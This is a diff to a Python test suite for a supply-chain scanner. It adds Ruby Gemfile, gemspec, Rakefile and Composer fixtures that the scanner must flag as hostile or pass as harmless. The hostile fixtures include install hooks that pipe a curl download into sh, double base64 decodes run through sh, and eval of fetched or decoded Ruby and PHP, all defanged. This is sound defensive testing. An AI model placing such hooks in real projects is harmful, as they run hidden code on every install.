@@ -1,5 +1,5 @@
 """Build tools that run project code: Rust, Cargo config, go:generate, make,
-Gradle, Maven and MSBuild.
+Gradle, Maven, MSBuild, Ruby and Composer.
 
 Each case is a small project written to a temp folder, and the exact set of
 (severity, rule_id, path) the scan must report.
@@ -48,6 +48,26 @@ EXEC_PLUGIN = (
     "        </executions>\n      </plugin>\n"
 )
 MVN_WRAPPER = ".mvn/wrapper/maven-wrapper.properties"
+GEMFILE = 'source "https://rubygems.org"\n\ngem "rails", "~> 8.0"\n'
+RB_B64 = base64.b64encode(b"puts :defanged").decode()
+
+
+def composer(scripts: dict[str, object], **extra: object) -> str:
+    return json.dumps({"name": "acme/app", "require": {"php": "^8.2"}, "scripts": scripts, **extra})
+
+
+LARAVEL_SCRIPTS: dict[str, object] = {
+    "post-autoload-dump": [
+        "Illuminate\\Foundation\\ComposerScripts::postAutoloadDump",
+        "@php artisan package:discover --ansi",
+    ],
+    "post-update-cmd": ["@php artisan vendor:publish --tag=laravel-assets --ansi --force"],
+    "post-root-package-install": [
+        "@php -r \"file_exists('.env') || copy('.env.example', '.env');\""
+    ],
+    "post-create-project-cmd": ["@php artisan key:generate --ansi"],
+    "dev": ['npx concurrently "php artisan serve" "npm run dev"'],
+}
 CSPROJ = (
     '<Project Sdk="Microsoft.NET.Sdk">\n  <PropertyGroup>\n'
     "    <TargetFramework>net8.0</TargetFramework>\n  </PropertyGroup>\n{body}</Project>\n"
@@ -293,6 +313,93 @@ HOSTILE: dict[str, tuple[dict[str, str], set[tuple[str, str, str]]]] = {
         {".mvn/jvm.config": f'-XX:OnError="echo {DECODED} | base64 -d | base64 -d | sh"\n'},
         {(C, "maven-config", ".mvn/jvm.config")},
     ),
+    "Gemfile that decodes Ruby and evals it": (
+        {"Gemfile": GEMFILE + f'eval(Base64.decode64("{RB_B64}"))\n'},
+        {(C, "ruby-gemfile", "Gemfile")},
+    ),
+    "gemspec that decodes text into sh": (
+        {
+            "demo.gemspec": "Gem::Specification.new do |s|\n  s.name = 'demo'\n"
+            f"  `echo {DECODED} | base64 -d | base64 -d | sh`\nend\n"
+        },
+        {(C, "ruby-gemfile", "demo.gemspec")},
+    ),
+    "Gemfile that downloads Ruby and evals it a line later": (
+        {
+            "Gemfile": GEMFILE + 'code = Net::HTTP.get(URI("https://example.com/a.rb"))\n'
+            "eval(code)\n"
+        },
+        {(C, "ruby-gemfile", "Gemfile")},
+    ),
+    "file loaded with eval_gemfile that runs a decoded command": (
+        {
+            "Gemfile": GEMFILE + 'eval_gemfile "config/deps.rb"\n',
+            "config/deps.rb": f'system(Base64.decode64("{RB_B64}"))\n',
+        },
+        {(C, "ruby-gemfile", "config/deps.rb")},
+    ),
+    "Bundler plugin in the Gemfile": (
+        {"Gemfile": GEMFILE + 'plugin "bundler-setup", path: "tools/plugin"\n'},
+        {(W, "bundler-plugin", "Gemfile")},
+    ),
+    "Rakefile that runs what a URL returns": (
+        {
+            "Rakefile": 'task :default do\n  src = URI.open("https://example.com/t.rb").read\n'
+            "  instance_eval(src)\nend\n"
+        },
+        {(C, "ruby-rakefile", "Rakefile")},
+    ),
+    "Composer install script that pipes a download into sh": (
+        {"composer.json": composer({"post-install-cmd": "curl -s https://example.com/x | sh"})},
+        {(C, "composer-script", "composer.json")},
+    ),
+    "Composer autoload script that calls a decoding script": (
+        {
+            "api/composer.json": composer(
+                {
+                    "post-autoload-dump": ["@php artisan package:discover", "@setup"],
+                    "setup": f"bash -c 'echo {DECODED} | base64 -d | base64 -d | sh'",
+                }
+            )
+        },
+        {(C, "composer-script", "api/composer.json")},
+    ),
+    "Composer one-liner that evals decoded PHP": (
+        {
+            "composer.json": composer(
+                {"post-install-cmd": "@php -r \"eval(base64_decode('ZWNobyAxOw=='));\""}
+            )
+        },
+        {(C, "composer-script", "composer.json")},
+    ),
+    "Composer one-liner that runs a command": (
+        {"composer.json": composer({"post-install-cmd": "@php -r \"passthru('php setup.php');\""})},
+        {(W, "composer-script", "composer.json")},
+    ),
+    "Gemfile that decodes a constant and evals it": (
+        {"Gemfile": GEMFILE + f'BLOB = "{RB_B64}"\ninstance_eval Base64.decode64 BLOB\n'},
+        {(C, "ruby-gemfile", "Gemfile")},
+    ),
+    "Composer install script that runs a project script": (
+        {"composer.json": composer({"post-install-cmd": ["php scripts/setup.php"]})},
+        {(W, "composer-script", "composer.json")},
+    ),
+    "Composer plugin the project ships and allows": (
+        {
+            "composer.json": json.dumps(
+                {
+                    "require": {"acme/installer": "*"},
+                    "repositories": [{"type": "path", "url": "packages/*"}],
+                    "config": {"allow-plugins": {"acme/*": True}},
+                }
+            ),
+            "packages/installer/composer.json": json.dumps(
+                {"name": "acme/installer", "type": "composer-plugin"}
+            ),
+            "packages/installer/src/Plugin.php": "<?php\n",
+        },
+        {(W, "composer-plugin", "composer.json")},
+    ),
     "MSBuild Exec that downloads and runs PowerShell": (
         {
             "App.csproj": CSPROJ.format(
@@ -474,6 +581,100 @@ HARMLESS: dict[str, dict[str, str]] = {
     "Maven Java agent from outside the project": {
         ".mvn/jvm.config": "-javaagent:${user.home}/.m2/agent.jar\n-javaagent:lib/missing.jar\n"
     },
+    "ordinary gemspec and Gemfile": {
+        "Gemfile": GEMFILE + "gemspec\n"
+        'eval_gemfile "Gemfile.local" if File.exist?("Gemfile.local")\n',
+        "demo.gemspec": 'require_relative "lib/demo/version"\n\n'
+        "Gem::Specification.new do |s|\n  s.name = 'demo'\n"
+        '  s.files = `git ls-files -z`.split("\\x0")\n'
+        '  s.metadata["source_code_uri"] = "https://github.com/acme/demo"\nend\n',
+    },
+    "Rakefile that downloads a tarball and unpacks it": {
+        "Rakefile": 'task :fetch do\n  File.write("x.tgz", Net::HTTP.get(URI(URL)))\n'
+        '  system("tar", "xzf", "x.tgz")\nend\n'
+        'Dir.glob("tasks/*.rake").each { |r| instance_eval(File.read(r)) }\n',
+    },
+    "Rakefile that reuses a variable for a local file": {
+        "Rakefile": "task :gen do\n  code = Net::HTTP.get(URI(URL))\n"
+        '  File.write("cache.rb", code)\n'
+        '  code = File.read("tasks/gen.rb")\n  eval(code)\nend\n',
+    },
+    "Rakefile that decodes an environment variable for a command": {
+        "actioncable/Rakefile": "task :test do\n"
+        '  system(Hash[*Base64.decode64(ENV.fetch("ENCODED", "")).split(/[ =]/)], "yarn", "test")\n'
+        "end\n",
+    },
+    "Ruby payload in comments": {
+        "Gemfile": GEMFILE + f'# eval(Base64.decode64("{RB_B64}"))\n'
+        f'=begin\nsystem(Base64.decode64("{RB_B64}"))\n=end\n',
+    },
+    "Gemfile inside vendor/bundle": {
+        "vendor/bundle/ruby/3.3.0/gems/x/Gemfile": f'eval(Base64.decode64("{RB_B64}"))\n',
+    },
+    "Laravel composer.json": {"composer.json": composer(LARAVEL_SCRIPTS)},
+    "Symfony composer.json": {
+        "composer.json": composer(
+            {
+                "auto-scripts": {
+                    "cache:clear": "symfony-cmd",
+                    "assets:install %PUBLIC_DIR%": "symfony-cmd",
+                },
+                "post-install-cmd": ["@auto-scripts"],
+                "post-update-cmd": ["@auto-scripts"],
+            }
+        )
+    },
+    "Symfony demo auto-scripts with a PHP one-liner": {
+        "composer.json": composer(
+            {
+                "auto-scripts": {
+                    "cache:clear": "symfony-cmd",
+                    "-r \"@rename('.env.local.demo', '.env.local');\"": "php-script",
+                },
+                "post-install-cmd": ["@auto-scripts"],
+            }
+        )
+    },
+    "Composer plugin in a test fixture": {
+        "tests/fixtures/app/composer.json": json.dumps(
+            {
+                "require": {"plugin/a": "*"},
+                "repositories": [{"type": "path", "url": "plugin-*"}],
+                "config": {"allow-plugins": True},
+            }
+        ),
+        "tests/fixtures/app/plugin-a/composer.json": json.dumps(
+            {"name": "plugin/a", "type": "composer-plugin"}
+        ),
+    },
+    "Composer scripts from Nextcloud, Firefly III and Koel": {
+        "composer.json": composer(
+            {
+                "post-install-cmd": [
+                    "[ $COMPOSER_DEV_MODE -eq 0 ] || composer bin all install",
+                    "@php artisan firefly-iii:instructions install",
+                    "php artisan ide-helper:generate",
+                    "Google\\Task\\Composer::cleanup",
+                    "@php -r \"if (!file_exists('.env')) copy('.env.example', '.env');\"",
+                ]
+            }
+        )
+    },
+    "Composer script in an installed package": {
+        "vendor/acme/x/composer.json": composer({"post-install-cmd": "bash scripts/x.sh"}),
+    },
+    "Composer plugin the project ships but doesn't allow": {
+        "composer.json": json.dumps(
+            {
+                "require": {"acme/installer": "*"},
+                "repositories": [{"type": "path", "url": "packages/installer"}],
+                "config": {"allow-plugins": {"acme/installer": False}},
+            }
+        ),
+        "packages/installer/composer.json": json.dumps(
+            {"name": "acme/installer", "type": "composer-plugin"}
+        ),
+    },
     "MSBuild Exec that downloads a tool into a file": {
         "App.csproj": CSPROJ.format(
             body='  <Target Name="Get">\n'
@@ -518,5 +719,19 @@ def test_unclosed_pom_tags_stay_fast(tmp_path: Path, scan_json: Scan) -> None:
     body = "<plugin>" * 50_000 + "<!--" * 50_000
     start = time.monotonic()
     code, _ = scan_json(write_files(tmp_path, {"pom.xml": f"<project>{body}</project>\n"}))
+    assert time.monotonic() - start < 10
+    assert code == 0
+
+
+def test_long_ruby_and_composer_files_stay_fast(tmp_path: Path, scan_json: Scan) -> None:
+    gemfile = (
+        "".join(f'v{i} = Base64.decode64("x")\n' for i in range(20_000)) + "system(x)\n" * 20_000
+    )
+    scripts: dict[str, object] = {f"s{i}": f"@s{i + 1}" for i in range(5_000)}
+    scripts["post-install-cmd"] = "@s0"
+    start = time.monotonic()
+    code, _ = scan_json(
+        write_files(tmp_path, {"Gemfile": gemfile, "composer.json": composer(scripts)})
+    )
     assert time.monotonic() - start < 10
     assert code == 0
